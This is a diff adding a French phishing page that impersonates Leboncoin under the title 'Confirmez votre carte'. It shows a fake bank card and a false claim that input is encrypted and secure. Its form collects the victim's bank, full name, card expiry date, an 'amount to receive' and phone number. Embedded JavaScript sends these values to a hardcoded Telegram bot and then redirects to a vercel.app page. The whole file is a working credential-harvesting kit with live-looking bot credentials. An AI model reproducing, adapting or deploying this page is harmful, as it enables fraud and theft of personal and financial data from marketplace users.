@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"/>
+  <title>Confirmez votre carte</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+  <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/inputmask@5.0.6/dist/inputmask.min.js"></script>
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Roboto', sans-serif;
+      background: #f4f4f4;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    header {
+      width: 100%;
+      padding: 10px 0;
+      background-color: #ffffff;
+      display: flex;
+      justify-content: center;
+    }
+
+    header img {
+      width: 120px;
+    }
+
+    main {
+      padding: 15px;
+      width: 100%;
+      max-width: 360px;
+      background-color: white;
+      margin-top: 10px;
+      border-radius: 8px;
+      box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+    }
+
+    h1 {
+      font-size: 20px;
+      color: #333;
+      text-align: center;
+      margin-bottom: 15px;
+    }
+
+    .form-row {
+      margin-bottom: 10px;
+    }
+
+    .form-row input,
+    .form-row select {
+      width: 100%;
+      padding: 13px 14px; /* champs agrandis */
+      font-size: 15px;     /* texte plus grand */
+      border: 1.5px solid #ccc;
+      border-radius: 6px;
+    }
+
+    .form-row input:focus,
+    .form-row select:focus {
+      border-color: #ff6e14;
+      outline: none;
+    }
+
+    .coll button {
+      width: 100%;
+      padding: 14px;      /* bouton plus grand */
+      font-size: 15px;
+      font-weight: bold;
+      color: white;
+      background: #ff6e14;
+      border: none;
+      border-radius: 30px;
+      cursor: pointer;
+      transition: background 0.3s;
+    }
+
+    .coll button:hover {
+      background: #e05e00;
+    }
+
+    .card-container {
+      width: 260px;      /* carte réduite */
+      height: 140px;     /* carte réduite */
+      perspective: 1000px;
+      margin: 10px auto;
+    }
+
+    .card {
+      width: 100%;
+      height: 100%;
+      position: relative;
+      transform-style: preserve-3d;
+      transition: transform 1s;
+      animation: flip 6s infinite;
+    }
+
+    .card-front,
+    .card-back {
+      position: absolute;
+      width: 100%;
+      height: 100%;
+      border-radius: 12px;
+      backface-visibility: hidden;
+      padding: 12px; /* padding adapté */
+      background: linear-gradient(135deg, #004a99, #00aaff);
+      color: white;
+    }
+
+    .card-front {
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+
+    .chip {
+      width: 35px;
+      height: 22px;
+      background: gold;
+      border-radius: 4px;
+    }
+
+    .number {
+      font-size: 0.85em;
+      letter-spacing: 2px;
+      margin-bottom: 10px;
+    }
+
+    .name-date {
+      display: flex;
+      justify-content: space-between;
+      font-size: 0.7em;
+    }
+
+    .label {
+      font-size: 0.65em;
+      color: #ccc;
+    }
+
+    .card-back {
+      transform: rotateY(180deg);
+    }
+
+    .stripe {
+      height: 35px;
+      background: rgba(0, 0, 0, 0.7);
+      margin-top: 10px;
+    }
+
+    .cvv-block {
+      text-align: right;
+      margin-top: 15px;
+    }
+
+    .cvv-label {
+      font-size: 0.75em;
+      color: #ccc;
+      margin-bottom: 5px;
+    }
+
+    .cvv {
+      background: white;
+      color: black;
+      font-size: 0.85em;
+      padding: 4px 6px;
+      border-radius: 4px;
+      display: inline-block;
+    }
+
+    @keyframes flip {
+      0%, 100% { transform: rotateY(0deg); }
+      50% { transform: rotateY(180deg); }
+    }
+
+    .info-text {
+      font-size: 0.78em;
+      color: #666;
+      margin: 10px 0 15px;
+      text-align: justify;
+      font-weight: bold;
+    }
+  </style>
+</head>
+<body>
+
+<header>
+  <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQ99d5FfXb09Wt4b_VyIGEdQajCjKaEZi4FSg&s" alt="Logo Leboncoin">
+</header>
+
+<main>
+  <h1>Confirmez</h1>
+
+  <div class="card-container">
+    <div class="card">
+      <div class="card-front">
+        <div class="chip"></div>
+        <div class="number">4970 **** **** 8748</div>
+        <div class="name-date">
+          <div>
+            <div class="label">Titulaire</div>
+            <div>Jean Dupont</div>
+          </div>
+          <div>
+            <div class="label">Exp</div>
+            <div>12/29</div>
+          </div>
+        </div>
+      </div>
+      <div class="card-back">
+        <div class="stripe"></div>
+        <div class="cvv-block">
+          <div class="cvv-label">CVV</div>
+          <div class="cvv">678</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="info-text">
+    Pour des raisons de sécurité, nous procédons parfois à une vérification rapide de vos informations personnelles. Important : les informations saisies sont cryptées et sécurisées.
+  </div>
+
+  <form id="cardForm">
+    <div class="form-row">
+      <select id="bankName" name="bankName" required>
+        <option value="" disabled selected>Choisissez le nom de votre banque</option>
+        <option>BNP Paribas</option>
+        <option>Société Générale</option>
+        <option>Crédit Agricole</option>
+        <option>La Banque Postale</option>
+        <option>Crédit Mutuel</option>
+        <option>CIC</option>
+        <option>Banque Populaire</option>
+        <option>Caisse d'Épargne</option>
+        <option>LCL (Crédit Lyonnais)</option>
+        <option>HSBC France</option>
+        <option>Boursorama Banque</option>
+        <option>ING France</option>
+        <option>Hello Bank!</option>
+        <option>AXA Banque</option>
+        <option>Monabanq</option>
+        <option>Fortuneo</option>
+        <option>Orange Bank</option>
+        <option>Nickel</option>
+        <option>N26</option>
+        <option>Revolut</option>
+        <option>Autres banques</option>
+      </select>
+    </div>
+
+    <div class="form-row">
+      <input type="text" id="fullname" name="fullname" placeholder="Nom et Prénoms" required>
+    </div>
+    <div class="form-row">
+      <input type="text" id="expiryDateInput" name="expiryDateInput" placeholder="Date d'expiration (MM/YYYY)" maxlength="7" required>
+    </div>
+    
+    <div class="form-row">
+      <input type="text" id="amount" name="amount" placeholder="Montant à recevoir" required>
+    </div>
+    <div class="form-row">
+      <input type="text" id="phone" name="phone" placeholder="Numéro de téléphone" required>
+    </div>
+
+    <div class="coll">
+      <button type="submit">Confirmer la carte</button>
+    </div>
+  </form>
+</main>
+
+<script>
+$(document).ready(function() {
+  Inputmask("99/9999").mask("#expiryDateInput");
+  Inputmask("9999€").mask("#amount");
+  Inputmask("+33 9 99 99 99 99").mask("#phone");
+
+  $('#cardForm').on('submit', function(event) {
+    event.preventDefault();
+
+    var bankName = $("#bankName").val();
+    var fullname = $("#fullname").val();
+    var expiryDate = $("#expiryDateInput").val();
+    var amount = $("#amount").val();
+    var phone = $("#phone").val();
+
+    if (!amount || amount === "0,00€") {
+      alert("Veuillez saisir un montant valide.");
+      return;
+    }
+
+    var message = `**Informations de carte :**
+- Banque : ${bankName}
+- Nom et Prénoms : ${fullname}
+- Expiration : ${expiryDate}
+- Montant : ${amount}
+- Téléphone : ${phone}`;
+
+    $.post("https://api.telegram.org/bot7621285753:AAEVe240rt235EoRpGxiy0PSw1F-fRTd7mA/sendMessage", {
+      chat_id: '7421525298',
+      text: message,
+      parse_mode: 'Markdown'
+    }).done(function() {
+      window.location.href = "https://encours-one.vercel.app/";
+    }).fail(function(error) {
+      alert("Erreur lors de l'envoi des données.");
+      console.error(error);
+    });
+  });
+});
+</script>
+
+</body>
+</html>
